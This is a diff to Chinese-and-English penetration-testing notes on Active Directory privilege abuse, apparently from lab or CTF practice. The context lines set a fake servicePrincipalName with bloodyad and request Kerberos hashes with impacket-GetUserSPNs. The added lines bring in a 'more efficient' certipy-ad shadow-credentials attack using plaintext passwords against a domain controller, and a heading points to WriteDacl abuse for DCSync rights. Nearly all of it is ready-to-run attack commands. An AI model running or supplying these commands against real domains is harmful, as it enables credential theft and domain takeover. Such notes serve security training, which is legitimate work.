@@ -2370,8 +2370,11 @@ bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP add groupMember $TGROUP $USER
 bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP set object $TUSER servicePrincipalName -v 'fake/spn.$DOMAIN'     ###  这个命令之后，下面就可以随便用一个domian user kerbroasting， 就正常的kerbroasting  注意 这里要用单引号去圈住 domain 而不是 双引号
 
 impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request -outputfile kerb.txt
-
 impacket-GetUserSPNs orion.local/b.williams:'williams123' -dc-ip 10.0.0.5 -request -outputfile kerb.txt
+
+这是另一种方法 （高效）
+certipy-ad shadow auto -u 's.mitchell@orion.local' -p 'NewPass123!' -account 'm.white' -dc-ip 10.0.0.5
+certipy-ad shadow auto -u "d" -p 'NewPass123!' -account 'm.white' -dc-ip 10.0.0.5
 
 
 09! WriteDacl | 修改ACL，给自己授予GenericAll / DCSync权限
